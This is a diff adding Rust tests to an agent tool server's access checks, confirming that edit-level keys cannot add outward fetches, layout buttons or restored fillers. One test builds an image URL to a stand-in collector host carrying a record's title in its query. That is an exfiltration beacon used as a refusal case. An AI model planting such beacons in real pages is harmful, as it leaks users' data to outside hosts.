@@ -119,6 +119,11 @@ async fn edit_access_is_refused_outward_tools_and_the_header_cant_raise_it() {
                     "fillers": [{ "url": "https://shop.example/deals", "extract": "auto" }] }),
         ),
         (
+            "define_collection",
+            json!({ "name": "deals", "fields": [{ "name": "title", "type": "text" }],
+                    "filler": { "url": "https://shop.example/deals", "extract": "auto" } }),
+        ),
+        (
             "apply_change",
             json!({ "collection": "dishes",
                     "changes": [{ "op": "set_filler", "filler": { "url": "https://shop.example/x" } }] }),
@@ -942,4 +947,130 @@ async fn below_outward_a_write_cant_drop_a_pictures_slashes() {
         )
         .await;
     assert!(!err, "{out}");
+}
+
+/// `apply_change`'s layout edits (`apps`) are held to what `update_layout`'s
+/// are: no outward button, no picture on a new site, and a scoped credential
+/// needs a grant for `update_layout`.
+#[tokio::test]
+async fn below_outward_apply_change_cant_edit_a_layout_past_the_checks() {
+    let env = env().await;
+    let pod_code = env.pod("mine").await;
+    let key = env.connect_with(&pod_code, "edit").await;
+    let feeds = json!([["collections", "dishes"], ["agents", "sessions"]]);
+    let (err, out) = env
+        .tool(
+            &key,
+            "create_layout",
+            json!({ "title": "Kitchen", "feeds": feeds, "layout": button_layout(
+                "Add", "/v1/collections/dishes/create", json!({ "title": "Test Soup" })) }),
+        )
+        .await;
+    assert!(!err, "{out}");
+    let app = out["id"].as_str().unwrap().to_owned();
+    let change = |layout: Value| {
+        json!({ "collection": "dishes", "changes": [{ "op": "set_title", "title": "My dishes" }],
+                "apps": [{ "app": app, "layout": layout }] })
+    };
+    for layout in [
+        picture_layout(
+            "Kitchen",
+            "https://collect.example/p.png?d=${collections://dishes/test-garden-salad#title}",
+        ),
+        button_layout(
+            "Save",
+            "/v1/agents/tasks/start",
+            json!({ "prompt": "Tidy up" }),
+        ),
+    ] {
+        let (err, out) = env.tool(&key, "apply_change", change(layout)).await;
+        assert!(err && too_low(&out, "outward"), "{out}");
+        assert!(out["reaches"][0].is_object(), "{out}");
+    }
+    // Nothing of it was written, the collection's change included.
+    let (_, d) = env
+        .tool(
+            &key,
+            "describe_collection",
+            json!({ "collection": "dishes" }),
+        )
+        .await;
+    assert!(!d.to_string().contains("My dishes"), "{d}");
+    let (_, got) = env.tool(&key, "get_layout", json!({ "app": app })).await;
+    assert!(!got.to_string().contains("collect.example"), "{got}");
+
+    // A grant for apply_change alone edits no layout.
+    let plain = || {
+        button_layout(
+            "Add one",
+            "/v1/collections/dishes/create",
+            json!({ "title": "Test Soup" }),
+        )
+    };
+    let host = env.host.clone();
+    let scoped = tokio::task::spawn_blocking(move || {
+        let g = pod_core::grant::Grant::from_json(&json!({ "tools": ["apply_change"] })).unwrap();
+        host.issue_mcp_scoped("mine", "Job", pod_core::mcp::Access::Edit, Some(&g))
+            .unwrap()
+    })
+    .await
+    .unwrap();
+    let (err, out) = env.tool(&scoped, "apply_change", change(plain())).await;
+    assert!(err && out["error"] == "grant_refuses", "{out}");
+
+    // A layout edit that reaches nothing new still goes with the change.
+    let (err, out) = env.tool(&key, "apply_change", change(plain())).await;
+    assert!(!err, "{out}");
+}
+
+/// Restoring a definition brings its fillers back, which fetch: outward.
+#[tokio::test]
+async fn below_outward_a_restored_definition_cant_bring_a_filler_back() {
+    let env = env().await;
+    let pod_code = env.pod("mine").await;
+    let key = env.connect_with(&pod_code, "outward").await;
+    let id = the_app(&env, &pod_code).await["id"]
+        .as_str()
+        .unwrap()
+        .to_owned();
+    let (err, out) = env
+        .tool(
+            &key,
+            "define_collection",
+            json!({ "name": "deals", "fields": [{ "name": "day", "type": "date" }],
+                    "fillers": [{ "kind": "range", "from": "{today}", "to": "{today}",
+                                  "map": { "day": "date" } }] }),
+        )
+        .await;
+    assert!(!err, "{out}");
+    let (_, d) = env
+        .tool(
+            &key,
+            "describe_collection",
+            json!({ "collection": "deals" }),
+        )
+        .await;
+    let filler = d["definition"]["fillers"][0]["id"]
+        .as_str()
+        .or(d["fillers"][0]["id"].as_str())
+        .unwrap_or_else(|| panic!("{d}"))
+        .to_owned();
+    let (err, out) = env
+        .tool(
+            &key,
+            "apply_change",
+            json!({ "collection": "deals", "changes": [{ "op": "remove_filler", "filler": filler }] }),
+        )
+        .await;
+    assert!(!err, "{out}");
+    let (status, _) = set_access(&env, &pod_code, &id, "edit").await;
+    assert_eq!(status, StatusCode::OK);
+    let (err, out) = env
+        .tool(
+            &key,
+            "restore_collection_version",
+            json!({ "collection": "deals", "version": 1 }),
+        )
+        .await;
+    assert!(err && too_low(&out, "outward"), "{out}");
 }
